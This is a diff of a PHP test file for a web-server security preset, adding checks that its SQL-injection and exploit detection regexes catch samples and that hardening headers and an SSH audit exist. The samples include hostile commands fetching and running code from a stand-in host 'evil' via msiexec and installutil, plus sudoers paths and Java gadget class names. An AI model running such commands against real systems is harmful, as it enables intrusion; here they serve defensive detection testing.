@@ -365,6 +365,11 @@ if (class_exists('SecpresetAPI')) {
 		&& preg_match($sqlRe, "1 or 'a'='a'") === 1
 		&& preg_match($sqlRe, '1 and "abc"="abc"') === 1
 		&& preg_match($sqlRe, 'hello world') === 0);
+	preset_check('SQL 注入正则扩展覆盖 MSSQL sys.dm_* 动态管理视图枚举',
+		is_string($sql)
+		&& preg_match($sqlRe, 'sys.dm_exec_requests') === 1
+		&& preg_match($sqlRe, 'sys.dm_os_sys_info') === 1
+		&& preg_match($sqlRe, 'hello world') === 0);
 	$exploit = $api->exploitPattern();
 	preset_check('漏洞利用载荷正则覆盖 JNDI/混淆/封装器/命令注入/LFI 且 XML 安全',
 		is_string($exploit)
@@ -669,6 +674,17 @@ if (class_exists('SecpresetAPI')) {
 		&& preg_match($exploitRe, 'powershell -w hidden -nop') === 1
 		&& preg_match($exploitRe, 'pwsh -windowstyle hidden -nop') === 1
 		&& preg_match($exploitRe, 'normal-value') === 0);
+	preset_check('漏洞利用正则扩展覆盖 /etc/sudoers/crontab、Java 链类与 msiexec/installutil/forfiles',
+		is_string($exploit)
+		&& preg_match($exploitRe, '/etc/sudoers') === 1
+		&& preg_match($exploitRe, '/etc/crontab') === 1
+		&& preg_match($exploitRe, 'AnnotationInvocationHandler') === 1
+		&& preg_match($exploitRe, 'TiedMapEntry') === 1
+		&& preg_match($exploitRe, 'MethodClosure') === 1
+		&& preg_match($exploitRe, 'msiexec /i http://evil/a.msi') === 1
+		&& preg_match($exploitRe, 'installutil http://evil/a.exe') === 1
+		&& preg_match($exploitRe, 'forfiles /p c:\\ /c calc') === 1
+		&& preg_match($exploitRe, 'normal-value') === 0);
 	preset_check('防 CC 挑战页包含引擎占位符与 HTTP 头',
 		strpos($api->challengeHtml(), 'HTTP/1.1 200 OK') === 0
 		&& strpos($api->challengeHtml(), 'cbk_defender_') !== false);
@@ -682,7 +698,8 @@ if (class_exists('SecpresetAPI')) {
 		&& strpos($api->challengeHtml(), "base-uri 'none'") !== false);
 	preset_check('防 CC 挑战页附加 Permissions-Policy 与 COOP 防能力滥用/跨源窗口',
 		strpos($api->challengeHtml(), 'Permissions-Policy: geolocation=()') !== false
-		&& strpos($api->challengeHtml(), 'Cross-Origin-Opener-Policy: same-origin-allow-popups') !== false);
+		&& strpos($api->challengeHtml(), 'Cross-Origin-Opener-Policy: same-origin-allow-popups') !== false
+		&& strpos($api->challengeHtml(), 'X-Permitted-Cross-Domain-Policies: none') !== false);
 	preset_check('防 CC 挑战页禁止搜索引擎索引',
 		strpos($api->challengeHtml(), 'X-Robots-Tag: noindex, nofollow') !== false);
 	preset_check('动态静态资源白名单覆盖现代媒体字体',
@@ -1778,6 +1795,12 @@ if (class_exists('SecpresetAPI')) {
 		&& $hardChain['models']['mark_add_header#coop']['attr'] === 'Cross-Origin-Opener-Policy'
 		&& $hardChain['models']['mark_add_header#coop']['val'] === 'same-origin-allow-popups'
 		&& intval($hardChain['models']['mark_add_header#coop']['force']) === 0);
+	preset_check('响应链补充 X-DNS-Prefetch-Control: off 降低 DNS 预取泄露',
+		is_array($hardChain)
+		&& isset($hardChain['models']['mark_add_header#dnsprefetch'])
+		&& $hardChain['models']['mark_add_header#dnsprefetch']['attr'] === 'X-DNS-Prefetch-Control'
+		&& $hardChain['models']['mark_add_header#dnsprefetch']['val'] === 'off'
+		&& intval($hardChain['models']['mark_add_header#dnsprefetch']['force']) === 0);
 	preset_check('未启用 SSL 端口时不写入 HTTP→HTTPS 强制跳转链',
 		!isset($GLOBALS['pf_state']['site1']['chains']['BEGIN']['secpreset_https_redirect_v1']));
 	preset_check('首次应用写入预设版本标记用于后续升级迁移',
@@ -2272,7 +2295,8 @@ preset_check('安全页文案说明 X-Forwarded-Path/X-Real-IP/X-Forwarded-Serve
 	&& strpos($tpl, 'X-Client-IP') !== false
 	&& strpos($tpl, 'zsh_history') !== false
 	&& strpos($tpl, 'X-Original-Path') !== false
-	&& strpos($tpl, 'BCEL') !== false);
+	&& strpos($tpl, 'BCEL') !== false
+	&& strpos($tpl, 'sudoers') !== false);
 $vhostApi = (string) @file_get_contents($web . '/framework/api/vhost.api.php');
 preset_check('建站成功后按预设自动套用（失败不阻断建站）',
 	strpos($vhostApi, "'secpreset', 'applyForNewVhost'") !== false
@@ -2315,6 +2339,9 @@ preset_check('宿主安全体检审计 SSH PermitTunnel/GatewayPorts 转发风�
 preset_check('宿主安全体检审计 SSH X11Forwarding 风险',
 	strpos($libSecurity, 'x11forwarding') !== false
 	&& strpos($libSecurity, 'SSH 开启 X11 转发') !== false);
+preset_check('宿主安全体检审计 SSH MaxAuthTries 过高风险',
+	strpos($libSecurity, 'maxauthtries') !== false
+	&& strpos($libSecurity, 'SSH MaxAuthTries') !== false);
 $mk = (string) @file_get_contents($root . '/Makefile');
 preset_check('Makefile 提供 security-preset 一键入口',
 	strpos($mk, 'security-preset:') !== false);
